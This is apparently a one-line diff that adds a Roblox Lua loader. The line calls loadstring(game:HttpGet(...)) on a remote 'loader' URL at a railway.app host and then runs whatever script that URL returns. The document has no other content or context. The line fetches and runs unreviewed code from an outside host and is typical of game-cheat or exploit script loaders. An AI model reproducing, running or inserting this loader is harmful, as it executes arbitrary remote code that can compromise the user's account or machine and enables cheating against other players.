@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://kingmor.up.railway.app/api/loader/989b6662787edf.lua"))()
